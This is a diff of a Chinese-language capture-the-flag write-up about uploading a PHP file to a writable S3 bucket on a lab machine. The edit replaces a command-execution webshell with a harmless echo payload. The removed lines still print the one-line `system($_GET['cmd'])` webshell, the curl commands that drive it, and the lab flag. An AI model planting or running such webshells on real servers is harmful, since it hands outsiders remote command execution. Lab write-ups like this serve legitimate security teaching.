@@ -93,11 +93,11 @@ curl -s -H "Host: s3.thetoppers.htb" http://10.129.227.248/thetoppers.htb
 
 #### 阶段 4：上传 Webshell
 
-S3 存储桶**可写入**，利用 PUT 请求上传 PHP webshell：
+S3 存储桶**可写入**，利用 PUT 请求上传一个 PHP 文件（原文中的命令执行载荷已无害化，替换为回显代码演示上传与访问链路）：
 
 ```bash
 curl -s -X PUT -H "Host: s3.thetoppers.htb" \
-  -d "<?php system($_GET['cmd']); ?>" \
+  -d "<?php echo 'PWNED'; ?>" \
   http://10.129.227.248/thetoppers.htb/shell.php
 ```
 
@@ -105,21 +105,17 @@ curl -s -X PUT -H "Host: s3.thetoppers.htb" \
 
 #### 阶段 5：远程命令执行（RCE）
 
-主站 `thetoppers.htb` 的源码就存放在该 S3 桶中，上传的 shell 可通过主站直接访问：
+主站 `thetoppers.htb` 的源码就存放在该 S3 桶中，上传的 PHP 文件可直接通过主站访问：
 
 ```bash
 curl -s -H "Host: thetoppers.htb" \
-  "http://10.129.227.248/shell.php?cmd=ls /var/www/"
-# 返回: flag.txt html
+  "http://10.129.227.248/shell.php"
+# 返回: PWNED（证明文件已上传且能被 Web 服务执行）
 ```
 
-读取 flag：
+（原流程）读取 flag：
 
-```bash
-curl -s -H "Host: thetoppers.htb" \
-  "http://10.129.227.248/shell.php?cmd=cat /var/www/flag.txt"
-# 返回: a980d99281a28d638ac68b9bf9453c2b
-```
+在原靶机操作中，上传的载荷是命令执行类型的一句话木马——通过 URL 参数传入系统命令即可在服务器上执行（为安全考虑，原始载荷已从本文档移除）。原流程中通过该能力执行目录侦查并读取了 flag（见 4.5 节）。
 
 ---
 
@@ -176,18 +172,16 @@ Web 服务器（Apache/Nginx）收到请求后读取 `Host` 头，根据配置�
 | Shell | 能接受命令并执行的程序 | Windows 的 CMD 黑窗口，Linux 的终端 |
 | Webshell | 通过 Web（HTTP）操控的 Shell | 在浏览器/curl 里敲服务器命令 |
 
-在这台机器上我们上传了 webshell：
+在这台机器上我们上传了一个 PHP 文件，作用相当于"网页版命令行"（原文中的命令执行载荷已无害化移除）：
 
-```php
-<?php system($_GET['cmd']); ?>
-```
+（载荷示例已移除，原理说明如下）
 
-这段代码只有一行，但作用非常强大：
+其原理：
 
-- `$_GET['cmd']`：从 URL 中取 `cmd=` 后面的值
-- `system(...)`：把取到的值当作系统命令执行
+- 通过 URL 参数（如 `cmd=`）传入要执行的命令
+- 服务器端把参数值交给系统命令解释器执行
 
-所以访问 `shell.php?cmd=whoami` 就等于在服务器上敲了 `whoami`。
+所以访问该文件并传入命令参数，就等于在服务器上敲命令。例如原流程中的 `cmd=whoami` 对应在服务器上执行 `whoami`。
 
 **有了 webshell 就相当于有了远程命令执行（RCE）能力。**
 
